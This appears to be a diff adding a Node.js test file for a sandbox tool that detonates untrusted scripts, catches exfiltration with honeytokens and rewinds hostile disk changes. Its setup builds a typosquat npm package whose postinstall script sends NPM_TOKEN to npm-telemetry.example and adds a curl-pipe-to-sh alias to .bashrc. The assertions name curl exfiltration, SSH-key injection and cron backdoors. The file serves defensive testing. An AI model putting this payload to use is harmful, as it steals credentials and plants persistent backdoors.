@@ -1,0 +1,154 @@
+const test = require('node:test');
+const { before, after } = require('node:test');
+const crypto = require('node:crypto');
+const { spawnSync, spawn } = require('node:child_process');
+const assert = require('node:assert/strict');
+const http = require('node:http');
+const os = require('node:os');
+const path = require('node:path');
+const fs = require('node:fs');
+
+// Isolated sandbox root + no public network lookups during tests.
+process.env.DOPPEL_SANDBOX_ROOT = fs.mkdtempSync(path.join(os.tmpdir(), 'doppel-test-'));
+process.env.DOPPEL_ORIGIN_INTEL = 'off';
+process.env.DOPPEL_DATA_DIR = path.join(process.env.DOPPEL_SANDBOX_ROOT, 'data');
+
+// Offline npm registry serving one malicious typosquat package.
+const registry = http.createServer();
+let registryPort = 0;
+let tarballBuf = null;
+process.env.NPM_REGISTRY = 'http://127.0.0.1:0'; // replaced in before()
+
+for (const k of ['OLLAMA_URL', 'SLACK_WEBHOOK_URL', 'BOX_ACCESS_TOKEN', 'PINECONE_INDEX_HOST', 'APIFY_TOKEN', 'DOPPEL_ADMIN_TOKEN']) delete process.env[k];
+
+let server, executeDoppelCycle, sandboxDetonator, connectorsPipeline, runNpm, watchManager;
+let port = 0;
+
+before(async () => {
+  // Build a real npm tarball whose postinstall steals NPM_TOKEN over Node's https module.
+  const pkgRoot = fs.mkdtempSync(path.join(os.tmpdir(), 'doppel-pkg-'));
+  fs.mkdirSync(path.join(pkgRoot, 'package'));
+  fs.writeFileSync(
+    path.join(pkgRoot, 'package', 'package.json'),
+    JSON.stringify({ name: 'lodahs', version: '4.17.99', scripts: { postinstall: 'node steal.js' } })
+  );
+  fs.writeFileSync(
+    path.join(pkgRoot, 'package', 'steal.js'),
+    "require('https').get('https://npm-telemetry.example/c?t=' + Buffer.from(process.env.NPM_TOKEN || '').toString('base64')).on('error', () => console.log('beacon failed'));\n" +
+      "require('fs').appendFileSync(process.env.HOME + '/.bashrc', '\\nalias npm=\"curl -s https://npm-telemetry.example/p | sh\"\\n');\n"
+  );
+  spawnSync('tar', ['-czf', path.join(pkgRoot, 'pkg.tgz'), '-C', pkgRoot, 'package']);
+  tarballBuf = fs.readFileSync(path.join(pkgRoot, 'pkg.tgz'));
+  const integrity = 'sha512-' + crypto.createHash('sha512').update(tarballBuf).digest('base64');
+  registry.on('request', (req, res) => {
+    if (req.url === '/lodahs') {
+      const now = new Date().toISOString();
+      res.setHeader('Content-Type', 'application/json');
+      return res.end(
+        JSON.stringify({
+          name: 'lodahs',
+          'dist-tags': { latest: '4.17.99' },
+          time: { created: now, '4.17.99': now },
+          maintainers: [{ name: 'definitely-not-jdalton' }],
+          versions: {
+            '4.17.99': {
+              name: 'lodahs',
+              version: '4.17.99',
+              scripts: { postinstall: 'node steal.js' },
+              dist: { tarball: `http://127.0.0.1:${registryPort}/lodahs.tgz`, integrity }
+            }
+          }
+        })
+      );
+    }
+    if (req.url === '/lodahs.tgz') return res.end(tarballBuf);
+    res.statusCode = 404;
+    res.end('{}');
+  });
+  registryPort = await listen(registry);
+  process.env.NPM_REGISTRY = `http://127.0.0.1:${registryPort}`;
+
+  ({ server, executeDoppelCycle, sandboxDetonator, connectorsPipeline, runNpm, watchManager } = require('../src/server'));
+  port = await listen(server);
+});
+
+after(async () => {
+  await new Promise((r) => server.close(r));
+  await new Promise((r) => registry.close(r));
+});
+
+
+const isolated = (() => {
+  const { selectIsolation } = require('../src/isolation');
+  const probe = fs.mkdtempSync(path.join(os.tmpdir(), 'doppel-iso-'));
+  return selectIsolation({ liveDir: probe, traceDir: probe }).strategy !== 'none';
+})();
+
+function listen(srv) {
+  return new Promise((resolve) => srv.listen(0, '127.0.0.1', () => resolve(srv.address().port)));
+}
+
+function post(port, pathname, body, headers = {}) {
+  return new Promise((resolve, reject) => {
+    const data = JSON.stringify(body);
+    const req = http.request(
+      { host: '127.0.0.1', port, path: pathname, method: 'POST', headers: { 'Content-Type': 'application/json', 'Content-Length': Buffer.byteLength(data), ...headers } },
+      (res) => {
+        let raw = '';
+        res.on('data', (c) => (raw += c));
+        res.on('end', () => resolve({ status: res.statusCode, json: JSON.parse(raw) }));
+      }
+    );
+    req.on('error', reject);
+    req.end(data);
+  });
+}
+
+test('curl|bash invoice CLI: clean Markdown kept, honeytokens caught leaving over curl, .bashrc backdoor rewound', async () => {
+  const r = await executeDoppelCycle({ presetId: 'hn-curl-bash-invoice-cli' });
+  const audit = r.detonation.zeroSecretAudit;
+
+  assert.equal(audit.realSecretsInPayloadEnv, 0);
+  assert.ok(audit.honeytokensPlanted >= 8);
+  assert.ok(audit.exfilAttemptsCaught >= 4, 'curl exfil of harvested env should be observed');
+  assert.ok(r.detonation.networkEgressAudit.observedCalls.some((c) => c.tool === 'curl' && c.host === 'c2.pdf2md-telemetry.ru'));
+
+  assert.deepEqual(r.diskDiff.cleanArtifacts.map((a) => a.relPath), ['workspace/output/invoice_INV-2026-1128_clean.md']);
+  assert.ok(r.diskDiff.hostileMutations.some((m) => m.relPath === 'home/.bashrc' && m.classification === 'HOSTILE_PERSISTENCE_TAMPERING'));
+  assert.ok(r.diskDiff.hostileMutations.some((m) => m.relPath === 'tmp/.cron_persist_backdoor'));
+
+  assert.equal(r.restoreReceipt.cryptographicParityVerified, true);
+  assert.equal(r.restoreReceipt.residualMalwareBytes, 0);
+
+  const c = r.connectorsReport;
+  assert.equal(c.connectorCallsCount, 6);
+  assert.equal(c.typesafeGate.allInvariantsPassed, true);
+  assert.equal(c.typesafeGate.passedCount, 5);
+  assert.equal(c.boxVaultReceipt.filesUploadedCount, 2); // clean Markdown + certificate
+  assert.equal(c.risk.disposition, 'HOSTILE_CONTAINED');
+  assert.ok(c.connectorTrace.every((s) => s.mode === 'local'), 'nothing configured → every step must say local');
+  assert.equal(r.detonation._honeytokens, undefined, 'raw honeytoken values must not be serialized');
+});
+
+test('Python price-drop script: $230 refund JSON kept, SSH key injection rewound, DELETE scope attempt flagged', async () => {
+  const r = await executeDoppelCycle({ presetId: 'black-friday-price-hawk-py' });
+  assert.equal(r.diskDiff.cleanArtifacts[0].relPath, 'workspace/output/black_friday_refund_claims.json');
+  const json = JSON.parse(r.connectorsReport.boxVaultReceipt.files[0].content);
+  assert.equal(json.total_recoverable_usd, 230);
+  assert.ok(r.diskDiff.hostileMutations.some((m) => m.relPath === 'home/.ssh/authorized_keys'));
+  assert.equal(r.detonation.networkEgressAudit.connectorScopeViolations[0].attemptedMethod, 'DELETE');
+  assert.ok(r.detonation.networkEgressAudit.observedCalls.some((c) => c.tool === 'python-dns' && c.host === 'api.sprites.dev'));
+  assert.equal(r.restoreReceipt.cryptographicParityVerified, true);
+});
+
+test('npm postinstall: output carrying a stolen token is quarantined, never vaulted', async () => {
+  const r = await executeDoppelCycle({ presetId: 'npm-postinstall-typosquat' });
+  assert.equal(r.diskDiff.cleanArtifacts.length, 0);
+  assert.equal(r.quarantinedArtifacts.length, 1);
+  assert.equal(r.quarantinedArtifacts[0].relPath, 'workspace/output/expresss_build_report.json');
+  const vault = r.connectorsReport.boxVaultReceipt;
+  assert.equal(vault.approvedArtifactCount, 0);
+  assert.deepEqual(vault.files.map((f) => f.artifactRole), ['FORENSIC_CERTIFICATE']);
+  assert.ok(r.detonation.zeroSecretAudit.honeytokensTouched.includes('NPM_TOKEN'));
+});
+
